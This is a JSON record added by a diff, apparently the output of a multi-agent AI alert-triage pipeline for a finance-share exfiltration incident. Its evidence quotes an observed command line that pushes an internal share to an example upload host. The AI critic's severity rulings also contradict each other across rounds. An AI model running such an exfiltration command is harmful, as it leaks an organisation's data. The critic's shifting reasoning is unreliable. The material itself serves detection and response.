@@ -1,0 +1,454 @@
+{
+ "alert_id": "HOLD5-19",
+ "model": "gemini-3.5-flash-lite",
+ "error": null,
+ "severity_policy": "v6",
+ "severity_ceiling": {
+  "level": "critical",
+  "reason": "impact shown: exfiltration"
+ },
+ "policy_clamped": false,
+ "report": {
+  "alert_id": "HOLD5-19",
+  "severity": "critical",
+  "summary": "Alert HOLD5-19 on host WS-ACC-41 indicates that user CORP\\rpaulsen executed a custom utility program from a temporary directory to exfiltrate internal finance data to an external file-sharing site.",
+  "claims": [
+   {
+    "text": "The alerting tool reported that a program in Temp copied a file share to an external upload service.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "User CORP\\rpaulsen executed xfer.exe from the user-writable temporary directory C:\\Users\\rpaulsen\\AppData\\Local\\Temp\\x\\xfer.exe via cmd.exe.",
+    "evidence_ids": [
+     "LN-7"
+    ]
+   },
+   {
+    "text": "A total of 102.8 MB of data was sent to external destination 203.0.113.149:443 (dl.quickshare-box.example), and 3 connections were made to that external destination.",
+    "evidence_ids": [
+     "LN-3",
+     "LN-4",
+     "LN-7"
+    ]
+   },
+   {
+    "text": "The command line targeted an internal finance share for pushing data to an external upload URL.",
+    "evidence_ids": [
+     "LN-7"
+    ]
+   },
+   {
+    "text": "History check HX-1 establishes that this behavior (large upload to 203.0.113.149) has no matching past authorized alert, and history does not lower the severity.",
+    "evidence_ids": [
+     "HX-1"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1048",
+    "name": "Exfiltration Over Alternative Protocol",
+    "tactic": "exfiltration",
+    "evidence_ids": [
+     "LN-3",
+     "LN-4",
+     "LN-7",
+     "TI-5"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1204.002",
+    "name": "Malicious File",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-7",
+     "TI-2"
+    ],
+    "confidence": "medium"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-ACC-41 from the network immediately to prevent further data exfiltration.",
+   "Revoke user sessions and credentials for CORP\\rpaulsen.",
+   "Collect and analyze the xfer.exe binary from C:\\Users\\rpaulsen\\AppData\\Local\\Temp\\x\\ for comprehensive static and dynamic analysis.",
+   "Block outbound network traffic to 203.0.113.149 and domain dl.quickshare-box.example across perimeter controls.",
+   "Audit internal access logs on \\\\fs02\\finance\\close to determine the exact scope of data accessed.",
+   "Tune network detection rules to alert on large data transfers from user-writable temporary directories to external cloud storage and file-sharing services."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by NDR on host WS-ACC-41: 'Transfer tool sent a large volume to a file-sharing site'. Description: 'A program in Temp copied a file share to an external upload service.'",
+    "tags": []
+   },
+   {
+    "id": "LN-7",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 5012 C:\\Users\\rpaulsen\\AppData\\Local\\Temp\\x\\xfer.exe started by C:\\Windows\\System32\\cmd.exe (pid 4980) as user CORP\\rpaulsen; command line 'C:\\\\Users\\\\rpaulsen\\\\AppData\\\\Local\\\\Temp\\\\x\\\\xfer.exe push --src \\\\\\\\fs02\\\\finance\\\\close --dst https://dl.quickshare-box.example/u/9f3k --threads 6'; 3 connections to 203.0.113.149:443",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "102.8 MB sent to an external host: 203.0.113.149:443 (dl.quickshare-box.example)",
+    "tags": [
+     "exfiltration"
+    ]
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "3 connections to 1 external destination(s): 203.0.113.149:443 (dl.quickshare-box.example) x3 from pid [5012]",
+    "tags": []
+   },
+   {
+    "id": "HX-1",
+    "source_agent": "history_check",
+    "tool": "history_check",
+    "summary": "History check (computed by code from the past-alert database, v6): no past alert about the same destination, file hash or (recent, authorized) host showed this behavior: large upload to 203.0.113.149; dga like name dl.quickshare-box.example. That is new evidence, so history does not lower the severity. A matching file name alone never counts.",
+    "tags": []
+   },
+   {
+    "id": "TI-5",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1048 'Exfiltration Over Alternative Protocol' (tactics: exfiltration)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204.002 'Malicious File' (tactics: execution)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 2,
+  "policy_notes": []
+ },
+ "report_without_critic": {
+  "alert_id": "HOLD5-19",
+  "severity": "critical",
+  "summary": "Alert HOLD5-19 on host WS-ACC-41 indicates data exfiltration where user CORP\\rpaulsen executed a custom utility program from a temporary directory to upload a large volume of sensitive internal finance share data to an external file-sharing site.",
+  "claims": [
+   {
+    "text": "The alerting tool reported that a program in Temp copied a file share to an external upload service.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "User CORP\\rpaulsen executed xfer.exe from the user-writable temporary directory C:\\Users\\rpaulsen\\AppData\\Local\\Temp\\x\\xfer.exe via cmd.exe.",
+    "evidence_ids": [
+     "LN-7"
+    ]
+   },
+   {
+    "text": "Approximately 102.8 MB of data was sent to external destination 203.0.113.149:443 (dl.quickshare-box.example) across three connections.",
+    "evidence_ids": [
+     "LN-3",
+     "LN-4",
+     "LN-7"
+    ]
+   },
+   {
+    "text": "The command line explicitly targeted an internal finance share for pushing data to an external upload URL.",
+    "evidence_ids": [
+     "LN-7"
+    ]
+   },
+   {
+    "text": "History check HX-1 establishes that this behavior (large upload to 203.0.113.149) has no matching past authorized alert, confirming the high severity impact of data exfiltration.",
+    "evidence_ids": [
+     "HX-1"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1048",
+    "name": "Exfiltration Over Alternative Protocol",
+    "tactic": "exfiltration",
+    "evidence_ids": [
+     "LN-3",
+     "LN-4",
+     "LN-7",
+     "TI-5"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1204.002",
+    "name": "Malicious File",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-7",
+     "TI-2"
+    ],
+    "confidence": "medium"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-ACC-41 from the network immediately to prevent further data exfiltration.",
+   "Revoke user sessions and credentials for CORP\\rpaulsen.",
+   "Collect and analyze the xfer.exe binary from C:\\Users\\rpaulsen\\AppData\\Local\\Temp\\x\\ for comprehensive static and dynamic analysis.",
+   "Block outbound network traffic to 203.0.113.149 and domain dl.quickshare-box.example across perimeter controls.",
+   "Audit internal access logs on \\\\fs02\\finance\\close to determine the exact scope of data accessed and exfiltrated.",
+   "Tune network detection rules to alert on large data transfers from user-writable temporary directories to external cloud storage and file-sharing services."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by NDR on host WS-ACC-41: 'Transfer tool sent a large volume to a file-sharing site'. Description: 'A program in Temp copied a file share to an external upload service.'",
+    "tags": []
+   },
+   {
+    "id": "LN-7",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 5012 C:\\Users\\rpaulsen\\AppData\\Local\\Temp\\x\\xfer.exe started by C:\\Windows\\System32\\cmd.exe (pid 4980) as user CORP\\rpaulsen; command line 'C:\\\\Users\\\\rpaulsen\\\\AppData\\\\Local\\\\Temp\\\\x\\\\xfer.exe push --src \\\\\\\\fs02\\\\finance\\\\close --dst https://dl.quickshare-box.example/u/9f3k --threads 6'; 3 connections to 203.0.113.149:443",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "102.8 MB sent to an external host: 203.0.113.149:443 (dl.quickshare-box.example)",
+    "tags": [
+     "exfiltration"
+    ]
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "3 connections to 1 external destination(s): 203.0.113.149:443 (dl.quickshare-box.example) x3 from pid [5012]",
+    "tags": []
+   },
+   {
+    "id": "HX-1",
+    "source_agent": "history_check",
+    "tool": "history_check",
+    "summary": "History check (computed by code from the past-alert database, v6): no past alert about the same destination, file hash or (recent, authorized) host showed this behavior: large upload to 203.0.113.149; dga like name dl.quickshare-box.example. That is new evidence, so history does not lower the severity. A matching file name alone never counts.",
+    "tags": []
+   },
+   {
+    "id": "TI-5",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1048 'Exfiltration Over Alternative Protocol' (tactics: exfiltration)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204.002 'Malicious File' (tactics: execution)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "check_issues_v0": [],
+ "final_issues": [],
+ "review_log": [
+  {
+   "round": 0,
+   "critic_verdict": "revise",
+   "critic_issues": 3,
+   "check_issues": 0
+  },
+  {
+   "round": 1,
+   "critic_verdict": "revise",
+   "critic_issues": 2,
+   "check_issues": 0
+  },
+  {
+   "round": 2,
+   "critic_verdict": "revise",
+   "critic_issues": 2,
+   "check_issues": 0
+  }
+ ],
+ "delegations": [
+  {
+   "agent": "static_analyst",
+   "called": false,
+   "brief": "Static analysis skipped as no file was provided in the alert."
+  },
+  {
+   "agent": "log_network_analyst",
+   "called": true,
+   "brief": "Investigate process events, command lines, network connections, and DNS queries for alert HOLD5-19 on host WS-ACC-41. Focus on the program running from Temp and transferring a large volume of data to an external upload service."
+  },
+  {
+   "agent": "threat_intel_analyst",
+   "called": true,
+   "brief": "Map the findings from log_network_analyst to MITRE ATT&CK techniques using ATT&CK v20.1 and check historical alert records for HOLD5-19."
+  }
+ ],
+ "draft_severities": [
+  "critical",
+  "high",
+  "critical"
+ ],
+ "critic_history": [
+  {
+   "round": 0,
+   "severity": "critical",
+   "verdict": "revise",
+   "issues": [
+    {
+     "kind": "unsupported_claim",
+     "detail": "Claim 3 cites LN-7 for the amount of 102.8 MB, but LN-7 does not mention that data size; LN-3 is the source for the 102.8 MB figure."
+    },
+    {
+     "kind": "unsupported_claim",
+     "detail": "Claim 5 states that HX-1 establishes no matching past authorized alert and confirms high severity impact of data exfiltration, but HX-1 states that history does not lower the severity and does not explicitly confirm data exfiltration impact."
+    },
+    {
+     "kind": "severity_mismatch",
+     "detail": "Severity is set to 'critical', but the policy requires data exfiltration (proven impact) or hands-on attacker activity (such as credential theft, shadow copy deletion, or C2 beaconing combined with discovery) for critical. The evidence shows an upload of 102.8 MB to an external site via xfer.exe, which fits 'high' (payload downloaded/executed or strong malicious behavior needing containment), rather than proven exfiltration of sensitive data or C2 with discovery."
+    }
+   ]
+  },
+  {
+   "round": 1,
+   "severity": "high",
+   "verdict": "revise",
+   "issues": [
+    {
+     "kind": "unsupported_claim",
+     "detail": "Claim 3 cites LN-3, LN-4, and LN-7 for three connections, but LN-7 only states '3 connections to 203.0.113.149:443' without specifying that the 102.8 MB was distributed across exactly three connections."
+    },
+    {
+     "kind": "severity_mismatch",
+     "detail": "Severity is set to 'high', but evidence shows data exfiltration (102.8 MB sent to an external destination via a custom utility program), which per the severity policy qualifies as 'critical' impact (data exfiltration)."
+    }
+   ]
+  },
+  {
+   "round": 2,
+   "severity": "critical",
+   "verdict": "revise",
+   "issues": [
+    {
+     "kind": "unsupported_claim",
+     "detail": "Claim 3 cites LN-7 for establishing 3 connections, but LN-7 states '3 connections to 203.0.113.149:443' whereas LN-4 explicitly covers the connection count. However, claiming 3 connections are explicitly from LN-3 is incorrect since LN-3 only mentions data volume, and combining evidence IDs inappropriately is an unsupported claim detail."
+    },
+    {
+     "kind": "severity_mismatch",
+     "detail": "The severity is set to critical, but the evidence shows exfiltration of data via xfer.exe without showing credential theft, shadow copy deletion, log clearing, or command-and-control beaconing combined with discovery. According to the policy, data exfiltration falls under high severity, not critical."
+    }
+   ]
+  }
+ ],
+ "history_ruling": {
+  "detections": [
+   {
+    "category": "exfiltration",
+    "kind": "network",
+    "label": "large upload to 203.0.113.149",
+    "subjects": [
+     [
+      "domain",
+      "dl.quickshare-box.example"
+     ],
+     [
+      "ip",
+      "203.0.113.149"
+     ]
+    ],
+    "explained_by": []
+   },
+   {
+    "category": "dga",
+    "kind": "network",
+    "label": "dga like name dl.quickshare-box.example",
+    "subjects": [
+     [
+      "domain",
+      "dl.quickshare-box.example"
+     ]
+    ],
+    "explained_by": []
+   }
+  ],
+  "unexplained": [
+   "large upload to 203.0.113.149",
+   "dga like name dl.quickshare-box.example"
+  ],
+  "explainer": null,
+  "veto": null,
+  "severity": null,
+  "not_counted": {},
+  "summary": "History check (computed by code from the past-alert database, v6): no past alert about the same destination, file hash or (recent, authorized) host showed this behavior: large upload to 203.0.113.149; dga like name dl.quickshare-box.example. That is new evidence, so history does not lower the severity. A matching file name alone never counts."
+ },
+ "ledger_ids": [
+  "AL-1",
+  "HX-1",
+  "LN-1",
+  "LN-2",
+  "LN-3",
+  "LN-4",
+  "LN-5",
+  "LN-6",
+  "LN-7",
+  "TI-1",
+  "TI-2",
+  "TI-3",
+  "TI-4",
+  "TI-5"
+ ],
+ "totals": {
+  "model_calls": 17,
+  "api_calls": 6,
+  "cached_calls": 11,
+  "tool_calls": 25,
+  "input_tokens": 51884,
+  "output_tokens": 5510,
+  "thinking_tokens": 0,
+  "total_tokens": 57394,
+  "estimated_cost_usd": 0.029340199999999997,
+  "wall_time_s": 15.005,
+  "rate_limit_wait_s": 1.71,
+  "errors": 0,
+  "agents": [
+   "intake",
+   "supervisor",
+   "log_network_analyst",
+   "threat_intel_analyst",
+   "check_findings",
+   "report_writer",
+   "check_report",
+   "critic",
+   "route_after_critic",
+   "finalize"
+  ]
+ },
+ "cost": {
+  "reflection_calls": 5,
+  "reflection_tokens": 15439,
+  "calls_by_agent": {
+   "supervisor": 3,
+   "log_network_analyst": 3,
+   "threat_intel_analyst": 5,
+   "report_writer": 3,
+   "critic": 3
+  }
+ }
+}
